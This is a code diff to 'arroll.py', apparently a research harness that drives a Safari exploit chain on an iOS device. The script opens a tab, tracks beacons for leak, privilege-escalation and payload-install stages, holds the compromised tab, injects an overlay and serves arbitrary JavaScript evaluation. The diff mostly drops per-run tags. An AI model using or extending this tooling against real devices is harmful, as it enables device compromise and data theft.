@@ -2,16 +2,15 @@
 # The moonlit wings reflect the stars that guide me towards salvation.
 """arroll.py -- one roll of the air 12-roll gates campaign, self-contained.
 
-usage: arroll.py <UDID> <TAG> <url> <hold_s> <quiet_s> <cap_s> [automation]
+usage: arroll.py <UDID> <url> <hold_s> <quiet_s> <cap_s> [automation]
 
 Two ways to own the roll (W18_AUTOMATION):
 
   automation ON (default) -- one WebDriver session, owned end-to-end:
   1. create ONE new Safari tab (never navigates or closes any existing tab),
-  2. navigate the campaign URL (tag <TAG>),
+  2. navigate the campaign URL (tagless; one active tab at a time),
   3. follow this checkout's data/beacons.log from the offset taken before the
-     nav, filtering beacons to this tag (exact tag, or tag followed by '/' or
-     'b'; next-char check keeps ar1 distinct from ar10/11/12),
+     nav (all device beacons; no per-run tag filtering),
   4. terminal:
        - GATES: /pl/install ret true AND /pl/selftest ok true AND
          /pl/phasec ok true -> NO navigation, NO close: keep holding the tab
@@ -62,6 +61,8 @@ import time
 import urllib.error
 import urllib.parse
 import urllib.request
+
+import pwn_beacon as _pwn_beacon
 
 SAFARI = "com.apple.mobilesafari"
 # Which log the beacons are read from.  W18_BEACONS wins; the default is this
@@ -145,14 +146,14 @@ def carried_claim(uc1_x, pe_x):
 # Both campaign beacon-log shapes parse here without misreads (unit tests:
 # RESEARCH.md, cross-checked against the
 # server's own air-events.jsonl extraction):
-#   dated: 2026-12-10T09:49:53Z 203.0.113.3 /beacon/<tag>%2Fleak?%7B...%7D
-#   bare:  /beacon/<tag>%2Fleak?%7B...%7D                     (bare path)
+#   dated: 2026-12-10T09:49:53Z 203.0.113.3 /beacon/leak?%7B...%7D
+#   bare:  /beacon/leak?%7B...%7D                             (bare path)
 #   clock: 14:12:00 198.51.100.20 /beacon/...        (clock only, no Z/date)
 BEACON_RE = re.compile(r"^(?:(\S+)\s+(\S+)\s+)?/beacon/([^?\s]+)\??(\S*)")
 
 
 def parse_beacon(raw):
-    """One beacon-log line -> (ts, decoded tag path, q) or None.
+    """One beacon-log line -> (ts, decoded stage path, q) or None.
 
     q is the decoded JSON object when the payload parses, else the decoded
     raw query string (e.g. "INBUILD=1"), else None for queryless beacons.
@@ -160,13 +161,15 @@ def parse_beacon(raw):
     m = BEACON_RE.match(raw.strip())
     if not m:
         return None
-    # Host-loopback rows are the driver's own bookkeeping (/beacon/<tag>/drv/
+    # Host-loopback rows are the driver's own bookkeeping (/beacon/drv/
     # ...), not the page speaking: counting them fakes a nav (the first-beacon
     # signal) and inflates the beacon tally.
     if m.group(2) == "127.0.0.1":
         return None
     ts = m.group(1) or ""
     dec = urllib.parse.unquote(m.group(3))
+    _frame, stage, _legacy = _pwn_beacon.classify_target(dec)
+    dec = stage or dec
     q = None
     if m.group(4):
         try:
@@ -180,12 +183,10 @@ def stamp():
     return time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime())
 
 
-def marker(tag, what, payload="", cap=400):
+def marker(what, payload="", cap=400):
     """Driver-side beacon: same log, same clock as the page's beacons."""
-    if not tag:
-        return
-    url = "%s/beacon/%s/drv/%s?%s" % (
-        PWN, urllib.parse.quote(tag), urllib.parse.quote(what),
+    url = "%s/beacon/drv/%s?%s" % (
+        PWN, urllib.parse.quote(what),
         urllib.parse.quote(payload[:cap]))
     ctx = ssl.create_default_context()
     ctx.check_hostname = False
@@ -220,11 +221,10 @@ def effective_pairs(url, plan=None):
     if isinstance(plan, dict) and isinstance(plan.get("pairs"), list):
         return [(str(k), str(v)) for k, v in plan["pairs"]]
     parts = urllib.parse.urlsplit(str(url or ""))
-    m = re.match(r"^/r/([A-Za-z0-9_.-]+)$", parts.path or "")
-    if m:
+    if parts.path in ("/r", "/r/") or (parts.path or "").startswith("/r/"):
         try:
             import server as _server
-            p = _server.chain_plan(m.group(1), parts.query, "")
+            p = _server.chain_plan(parts.query, "")
             return [(str(k), str(v)) for k, v in p.get("pairs") or []]
         except Exception:
             pass
@@ -281,7 +281,7 @@ def cap_wanted(url, plan=None):
         return False
 
 
-async def capture_proof(session, tag, why):
+async def capture_proof(session, why):
     """One read-only proof eval, booked into the roll's own beacon log."""
     to = probe_timeout()
     pay = {"why": why}
@@ -292,7 +292,7 @@ async def capture_proof(session, tag, why):
         pay.update(ok=0, err="timeout(%.0fs)" % to)
     except Exception as exc:
         pay.update(ok=0, err=(repr(exc) or "unknown")[:160])
-    marker(tag, "cap", json.dumps(pay, separators=(",", ":")), cap=3500)
+    marker("cap", json.dumps(pay, separators=(",", ":")), cap=3500)
 
 
 def probe_timeout():
@@ -314,14 +314,6 @@ async def probe_tab(session):
         return False, "timeout(%.0fs)" % to, None
     except Exception as exc:
         return False, (repr(exc) or "unknown")[:120], None
-
-
-def own(dec, tag):
-    if dec == tag:
-        return True
-    if not dec.startswith(tag):
-        return False
-    return dec[len(tag)] in "/b"
 
 
 def truthy(v):
@@ -360,12 +352,12 @@ EVAL_WRAP = (
     "return __o;")
 
 
-def eval_dir(tag):
+def eval_dir():
     d = os.environ.get("W18_EVAL_DIR")
     if d:
         return d
     run = os.environ.get("W18_RUN_DIR") or os.path.join(
-        os.path.dirname(os.path.abspath(__file__)), "data", "runs", tag)
+        os.path.dirname(os.path.abspath(__file__)), "data", "runs", "current")
     return os.path.join(run, "eval")
 
 
@@ -451,7 +443,7 @@ async def eval_one(session, req):
                 "err": (repr(exc) or "unknown")[:300]}
 
 
-async def eval_serve(session, tag):
+async def eval_serve(session):
     """AF_UNIX JSON-lines inbox; commands are queued for the hold loop.
 
     One JSON line per request {"id":..,"js":"<function body>","timeout":..},
@@ -459,7 +451,7 @@ async def eval_serve(session, tag):
     request per connection.  Records: full replies appended to eval.log and
     a compact drv/eval beacon through marker().
     """
-    edir = eval_dir(tag)
+    edir = eval_dir()
     path = os.path.join(edir, "ctl.sock")
     os.makedirs(edir, mode=0o700, exist_ok=True)
     with contextlib.suppress(FileNotFoundError):
@@ -502,18 +494,18 @@ async def eval_serve(session, tag):
     srv = await asyncio.start_unix_server(handle, path=path)
     os.chmod(path, 0o600)
     print("%s EVAL ready %s" % (stamp(), path), flush=True)
-    marker(tag, "evalready", path)
+    marker("evalready", path)
     return srv, q
 
 
-async def eval_finish(srv, tag):
+async def eval_finish(srv):
     if srv is None:
         return
     with contextlib.suppress(Exception):
         srv.close()
         await srv.wait_closed()
     with contextlib.suppress(FileNotFoundError):
-        os.unlink(os.path.join(eval_dir(tag), "ctl.sock"))
+        os.unlink(os.path.join(eval_dir(), "ctl.sock"))
 
 
 def _envnum(name, default):
@@ -535,7 +527,7 @@ def locked_from_lockstate(text):
     return None
 
 
-async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
+async def main(udid, url, hold_s, quiet_s, cap_s, automation=True,
                bk=None, plan=None):
     t0 = time.time()
     if plan is None:
@@ -544,7 +536,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
             plan = _server.chain_plan_from_url(url)
         except Exception:
             plan = None
-    rec = {"tag": tag, "url": url, "start": stamp(), "hold_s": hold_s,
+    rec = {"url": url, "start": stamp(), "hold_s": hold_s,
            "quiet_s": quiet_s, "cap_s": cap_s, "automation": bool(automation)
            }
     if isinstance(plan, dict):
@@ -595,7 +587,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                 print("AROUT %s" % json.dumps(rec), flush=True)
                 return 3
             rec["tab"] = handle
-            marker(tag, "tab", handle)
+            marker("tab", handle)
 
         # take the log offset BEFORE the nav/open so nothing is missed
         with open(BLE, "rb") as fh:
@@ -609,11 +601,11 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                 nav_ok = True
                 rec["nav_s"] = round(time.time() - nav_t0, 2)
                 print("%s nav ok %.2fs %s" % (stamp(), rec["nav_s"], url), flush=True)
-                marker(tag, "nav", url)
+                marker("nav", url)
             except Exception as exc:
                 rec["nav_err"] = repr(exc)[:300]
                 print("%s nav error %.2fs %r" % (stamp(), time.time() - nav_t0, exc), flush=True)
-                marker(tag, "naverr", repr(exc))
+                marker("naverr", repr(exc))
         else:
             if bk is None:
                 rec["fatal"] = "no-automation needs a backend (bk_open_url)"
@@ -649,7 +641,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                            else {"ok": bool(opened)})
             print("%s OPEN %s" % (stamp(), json.dumps(rec["open"])[:400]),
                   flush=True)
-            marker(tag, "open", json.dumps(rec["open"],
+            marker("open", json.dumps(rec["open"],
                                           separators=(",", ":"))[:400])
             if not rec["open"].get("ok"):
                 rec["nav_err"] = ("hid open failed: %s"
@@ -685,8 +677,6 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                 if not pb:
                     continue
                 ts, dec, q = pb
-                if not own(dec, tag):
-                    continue
                 slim = json.dumps(q)[:240] if not isinstance(q, str) else q[:240]
                 print("%s BEACON %s %s" % (ts, dec, slim), flush=True)
                 fields["n_beacons"] += 1
@@ -698,10 +688,10 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                     print("%s nav ok %.2fs (no session: first own beacon) %s"
                           % (stamp(), rec["nav_first_beacon_s"], dec),
                           flush=True)
-                    marker(tag, "nav", "first-beacon")
-                if dec.endswith("/pooldone") and isinstance(q, dict):
+                    marker("nav", "first-beacon")
+                if dec == "pooldone" and isinstance(q, dict):
                     fields["pooldone"] = {"total": q.get("total"), "ms": q.get("ms")}
-                elif dec.endswith("/leak"):
+                elif dec == "leak":
                     fields["leak"] = qget(q, "R")
                     if NOCLASS_ABORT:
                         l12 = low12(fields["leak"])
@@ -710,35 +700,35 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                                   "the leak beacon's measured no-class "
                                   "signature" % (stamp(), fields["leak"], l12),
                                   flush=True)
-                            marker(tag, "abortnoclass", "R=%s" % fields["leak"])
+                            marker("abortnoclass", "R=%s" % fields["leak"])
                             fields["abort"] = {"reason": "no-class",
                                                "R": fields["leak"],
                                                "low12": "0x%03x" % l12}
                             fields["abort_at"] = time.time()
-                elif dec.endswith("/stage/uc1"):
+                elif dec == "stage/uc1":
                     fields["uc1"] = dump_clientx(q)
-                elif dec.endswith("/stage/pe"):
+                elif dec == "stage/pe":
                     fields["pe"] = dump_clientx(q)
                     if carried_claim(fields["uc1"], fields["pe"]) \
                             and not fields["abort"]:
                         print("%s ABORT carried (clientX=%s): the pe "
                               "stage did not claim R fresh"
                               % (stamp(), fields["pe"]), flush=True)
-                        marker(tag, "abortcarried",
+                        marker("abortcarried",
                                "clientX=%s" % fields["pe"])
                         fields["abort"] = {"reason": "carried",
                                            "clientX": fields["pe"]}
                         fields["abort_at"] = time.time()
-                elif dec.endswith("/D"):
+                elif dec == "D":
                     fields["D"] = qget(q, "pageY")
                     fields["d_at"] = time.time()
-                elif dec.endswith("/write"):
+                elif dec == "write":
                     fields["write"] = q
-                elif dec.endswith("/wdone"):
+                elif dec == "wdone":
                     fields["wdone"] = True
-                elif dec.endswith("/budget"):
+                elif dec == "budget":
                     fields["budget"] = True
-                elif "/pl/" in dec:
+                elif dec.startswith("pl/"):
                     name = dec.rsplit("/", 1)[-1]
                     fields["pl"][name] = q
                     if name == "install" and truthy(qget(q, "ret")):
@@ -787,7 +777,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
             # HOLD: keep this tab exactly as it is; no navigation, no close.
             print("%s GATES -> HOLDING tab %s (no nav, no close) until +%.0fs" % (
                 stamp(), handle or "hid", hold_s), flush=True)
-            marker(tag, "hold", "gates")
+            marker("hold", "gates")
             if automation:
                 # Automatic Halfboard: the pwn injects the overlay itself on
                 # the held tab instead of waiting for a manual eval.  Failure
@@ -807,7 +797,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                             stamp(), hb_pay.get("ok"), hb_bytes,
                             hb_pay.get("ms"), rec["halfboard"]["v"]),
                             flush=True)
-                        marker(tag, "halfboard", json.dumps(
+                        marker("halfboard", json.dumps(
                             rec["halfboard"], separators=(",", ":"))[:3400],
                             cap=3500)
                     except asyncio.CancelledError:
@@ -818,7 +808,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                             "err": (repr(exc) or "unknown")[:300]}
                         print("%s HALFBOARD inject failed: %s" % (
                             stamp(), rec["halfboard"]["err"]), flush=True)
-                        marker(tag, "halfboard", json.dumps(
+                        marker("halfboard", json.dumps(
                             rec["halfboard"], separators=(",", ":"))[:1000])
                 else:
                     rec["halfboard"] = {"skipped": 1}
@@ -841,8 +831,8 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                 ev_wedged = False
                 if eval_wanted():
                     try:
-                        ev_srv, ev_q = await eval_serve(session, tag)
-                        rec["eval"] = eval_dir(tag)
+                        ev_srv, ev_q = await eval_serve(session)
+                        rec["eval"] = eval_dir()
                     except Exception as exc:
                         print("%s EVAL setup failed: %r" % (stamp(), exc),
                               flush=True)
@@ -863,7 +853,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                             print("%s HOLD-PROBE t=+%.1f alive=%s val=%s err=%s"
                                   % (stamp(), el, alive, val or "-", err or "-"),
                                   flush=True)
-                            marker(tag, "holdprobe", json.dumps(
+                            marker("holdprobe", json.dumps(
                                 {"alive": alive, "t": round(el, 1),
                                  "err": err, "val": val},
                                 separators=(",", ":")))
@@ -872,7 +862,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                             next_probe = el + (2.0 if el < 20 else 30.0)
                             if cap_on and not cap_done and alive and el >= CAP_AT_S:
                                 cap_done = True
-                                await capture_proof(session, tag, "hold+%.0fs" % el)
+                                await capture_proof(session, "hold+%.0fs" % el)
                                 rec["cap"] = "done@%.0fs" % el
                         if ev_q is not None and not ev_wedged and not ev_q.empty():
                             req, fut = ev_q.get_nowait()
@@ -897,13 +887,13 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                                 fut.set_result(pay)
                             ev_wedged = str(pay.get("err", "")).startswith("timeout")
                             try:
-                                with open(os.path.join(eval_dir(tag), "eval.log"),
+                                with open(os.path.join(eval_dir(), "eval.log"),
                                           "a", encoding="utf-8") as fh:
                                     fh.write(json.dumps(
                                         pay, separators=(",", ":")) + "\n")
                             except OSError:
                                 pass
-                            marker(tag, "eval",
+                            marker("eval",
                                    json.dumps(pay, separators=(",", ":"))[:3400],
                                    cap=3500)
                             print("%s EVAL id=%s ok=%s ms=%s%s" % (
@@ -913,7 +903,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                                  if pay.get("err") else "")), flush=True)
                         await asyncio.sleep(1.0)
                 finally:
-                    await eval_finish(ev_srv, tag)
+                    await eval_finish(ev_srv)
                 rec["held_s"] = round(time.time() - t0, 1)
                 rec["hold_died_at"] = died_at
                 rec["hold_alive_at_end"] = bool(
@@ -921,7 +911,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                 print("%s HOLD-END held=%.0fs probes=%d died_at=%s"
                       % (stamp(), time.time() - t0, len(probes), died_at),
                       flush=True)
-                marker(tag, "holdend", json.dumps(
+                marker("holdend", json.dumps(
                     {"held": round(time.time() - t0),
                      "probes": len(probes), "died_at": died_at},
                     separators=(",", ":")))
@@ -934,7 +924,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                 if eval_wanted():
                     print("%s EVAL skipped: no WebDriver session "
                           "(automation off)" % stamp(), flush=True)
-                    marker(tag, "evalskip", "no-session")
+                    marker("evalskip", "no-session")
                 next_power = time.time() + max(600.0, power_s / 2.0)
                 last_note = 0.0
                 try:
@@ -963,7 +953,7 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                     rec["hold_alive_at_end"] = None
                     print("%s HOLD-END held=%.0fs probes=0 (no-probe)"
                           % (stamp(), time.time() - t0), flush=True)
-                    marker(tag, "holdend", json.dumps(
+                    marker("holdend", json.dumps(
                         {"held": round(time.time() - t0), "probes": 0,
                          "no_probe": True}, separators=(",", ":")))
         else:
@@ -973,18 +963,18 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                     await asyncio.wait_for(session.navigate_broswing_context("about:blank"), 25)
                     rec["blank_nav"] = "ok"
                     print("%s blank nav ok (same tab %s)" % (stamp(), handle), flush=True)
-                    marker(tag, "blanknav", "ok")
+                    marker("blanknav", "ok")
                 except Exception as exc:
                     rec["blank_nav"] = "failed: %r" % (exc,)
                     print("%s blank nav failed: %r" % (stamp(), exc), flush=True)
-                    marker(tag, "blanknav", repr(exc))
+                    marker("blanknav", repr(exc))
             elif bk is not None and hasattr(bk, "bk_park"):
                 # no session to park: force-quit the app (no relaunch)
                 try:
                     rec["park"] = await bk.bk_park()
                     print("%s park (dvt pkill, no relaunch) %s"
                           % (stamp(), rec["park"]), flush=True)
-                    marker(tag, "park", json.dumps(rec["park"],
+                    marker("park", json.dumps(rec["park"],
                                                   separators=(",", ":")))
                 except Exception as exc:
                     rec["park"] = "failed: %r" % (exc,)
@@ -998,11 +988,11 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
                 await asyncio.wait_for(session.stop_session(), 15)
                 rec["session"] = "released"
                 print("%s session released" % stamp(), flush=True)
-                marker(tag, "sessrel", "ok")
+                marker("sessrel", "ok")
             except Exception as exc:
                 rec["session"] = "release failed: %r" % (exc,)
                 print("%s session release failed: %r" % (stamp(), exc), flush=True)
-                marker(tag, "sessfail", repr(exc))
+                marker("sessfail", repr(exc))
         if automation and inspector is not None:
             try:
                 await inspector.close()
@@ -1030,11 +1020,11 @@ async def main(udid, tag, url, hold_s, quiet_s, cap_s, automation=True,
 
 
 if __name__ == "__main__":
-    rc = asyncio.run(main(sys.argv[1], sys.argv[2], sys.argv[3],
-                          float(sys.argv[4]) if len(sys.argv) > 4 else 5400,
-                          float(sys.argv[5]) if len(sys.argv) > 5 else 180,
-                          float(sys.argv[6]) if len(sys.argv) > 6 else 560,
-                          automation=(sys.argv[7].lower() not in ("0", "off",
+    rc = asyncio.run(main(sys.argv[1], sys.argv[2],
+                          float(sys.argv[3]) if len(sys.argv) > 3 else 5400,
+                          float(sys.argv[4]) if len(sys.argv) > 4 else 180,
+                          float(sys.argv[5]) if len(sys.argv) > 5 else 560,
+                          automation=(sys.argv[6].lower() not in ("0", "off",
                                                                  "false")
-                                      if len(sys.argv) > 7 else True)))
+                                      if len(sys.argv) > 6 else True)))
     sys.exit(rc)
